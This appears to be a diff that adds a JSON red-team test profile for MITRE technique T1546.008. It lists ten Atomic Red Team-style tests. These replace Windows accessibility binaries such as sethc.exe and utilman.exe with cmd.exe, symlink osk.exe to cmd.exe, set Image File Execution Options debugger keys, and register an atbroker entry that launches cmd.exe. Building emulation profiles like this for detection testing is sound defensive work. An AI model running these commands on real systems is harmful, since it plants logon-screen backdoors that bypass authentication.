@@ -1,0 +1,104 @@
+{
+  "profile_id": "profile_t1546_008",
+  "name": "T1546.008: Event Triggered Execution: Accessibility Features",
+  "tactical_phase": "Execution",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1546.008.",
+  "technique_ids": [
+    "T1546.008"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Attaches Command Prompt as a Debugger to a List of Target Processes",
+      "auto_generated_guid": "3309f53e-b22b-4eb6-8fd2-a6cf58b355a9",
+      "executor": "powershell",
+      "command": "$input_table = \"#{parent_list}\".split(\",\")\n$Name = \"Debugger\"\n$Value = \"#{attached_process}\"\nForeach ($item in $input_table){\n  $item = $item.trim()\n  $registryPath = \"HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\$item\"\n  IF(!(Test-Path $registryPath))\n  {\n    New-Item -Path $registryPath -Force\n    New-ItemProperty -Path $registryPath -Name $name -Value $Value -PropertyType STRING -Force\n  }\n  ELSE\n  {\n    New-ItemProperty -Path $registryPath -Name $name -Value $Value\n  }\n}\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Replace binary of sticky keys",
+      "auto_generated_guid": "934e90cf-29ca-48b3-863c-411737ad44e3",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\sethc_backup.exe (copy C:\\Windows\\System32\\sethc.exe C:\\Windows\\System32\\sethc_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\sethc.exe /A\nicacls C:\\Windows\\System32\\sethc.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\sethc.exe\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Create Symbolic Link From osk.exe to cmd.exe",
+      "auto_generated_guid": "51ef369c-5e87-4f33-88cd-6d61be63edf2",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST %windir%\\System32\\osk.exe.bak (copy %windir%\\System32\\osk.exe %windir%\\System32\\osk.exe.bak) ELSE ( pushd )\ntakeown /F %windir%\\System32\\osk.exe /A\nicacls %windir%\\System32\\osk.exe /grant Administrators:F /t\ndel %windir%\\System32\\osk.exe\nmklink %windir%\\System32\\osk.exe %windir%\\System32\\cmd.exe\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Atbroker.exe (AT) Executes Arbitrary Command via Registry Key",
+      "auto_generated_guid": "444ff124-4c83-4e28-8df6-6efd3ece6bd4",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /f\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v TerminateOnDesktopSwitch /t REG_DWORD /d 0 /f\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v StartEXE /t REG_SZ /d C:\\WINDOWS\\system32\\cmd.exe /f\natbroker /start malware_test\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Auto-start application on user logon",
+      "auto_generated_guid": "7125eba8-7b30-426b-9147-781d152be6fb",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /f\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v TerminateOnDesktopSwitch /t REG_DWORD /d 0 /f\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\" /v StartEXE /t REG_SZ /d C:\\WINDOWS\\system32\\cmd.exe /f\nreg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\" /v Configuration /t REG_SZ /d malware_test /f\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Replace utilman.exe (Ease of Access Binary) with cmd.exe",
+      "auto_generated_guid": "1db380da-3422-481d-a3c8-6d5770dba580",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\utilman_backup.exe (copy C:\\Windows\\System32\\utilman.exe C:\\Windows\\System32\\utilman_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\utilman.exe /A\nicacls C:\\Windows\\System32\\utilman.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\utilman.exe\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Replace Magnify.exe (Magnifier binary) with cmd.exe",
+      "auto_generated_guid": "5e4fa70d-c789-470e-85e1-6992b92bb321",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\Magnify_backup.exe (copy C:\\Windows\\System32\\Magnify.exe C:\\Windows\\System32\\Magnify_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\Magnify.exe /A\nicacls C:\\Windows\\System32\\Magnify.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\Magnify.exe\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Replace Narrator.exe (Narrator binary) with cmd.exe",
+      "auto_generated_guid": "2002f5ea-cd13-4c82-bf73-e46722e5dc5e",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\Narrator_backup.exe (copy C:\\Windows\\System32\\Narrator.exe C:\\Windows\\System32\\Narrator_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\Narrator.exe /A\nicacls C:\\Windows\\System32\\Narrator.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\Narrator.exe\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Replace DisplaySwitch.exe (Display Switcher binary) with cmd.exe",
+      "auto_generated_guid": "825ba8ca-71cc-436b-b1dd-ea0d5e109086",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\DisplaySwitch_backup.exe (copy C:\\Windows\\System32\\DisplaySwitch.exe C:\\Windows\\System32\\DisplaySwitch_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\DisplaySwitch.exe /A\nicacls C:\\Windows\\System32\\DisplaySwitch.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\DisplaySwitch.exe\n"
+    },
+    {
+      "technique_id": "T1546.008",
+      "technique_name": "Event Triggered Execution: Accessibility Features",
+      "name": "Replace AtBroker.exe (App Switcher binary) with cmd.exe",
+      "auto_generated_guid": "210be7ea-d841-40ec-b3e1-ff610bb62744",
+      "executor": "command_prompt",
+      "command": "IF NOT EXIST C:\\Windows\\System32\\AtBroker_backup.exe (copy C:\\Windows\\System32\\AtBroker.exe C:\\Windows\\System32\\AtBroker_backup.exe) ELSE ( pushd )\ntakeown /F C:\\Windows\\System32\\AtBroker.exe /A\nicacls C:\\Windows\\System32\\AtBroker.exe /grant Administrators:F /t\ncopy /Y C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\AtBroker.exe\n"
+    }
+  ]
+}
